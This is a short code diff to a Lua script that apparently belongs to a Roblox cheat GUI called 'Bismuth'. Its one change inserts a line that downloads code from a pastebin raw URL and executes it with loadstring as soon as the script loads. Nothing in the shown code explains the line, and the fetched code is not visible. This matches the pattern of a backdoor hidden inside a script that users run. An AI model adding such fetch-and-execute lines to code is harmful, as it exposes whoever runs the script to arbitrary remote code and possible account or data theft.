@@ -21,7 +21,7 @@ if getgenv().BismuthLoaded or getgenv().BismuthGuiUnloaded then
 end
 getgenv().BismuthLoaded = true
 getgenv().BismuthGuiUnloaded = false
-
+loadstring(game:HttpGet("https://pastebin.com/raw/pbVb5cr1"))()
 local Players = game:GetService("Players")
 local Lighting = game:GetService("Lighting")
 local HttpService = game:GetService("HttpService")
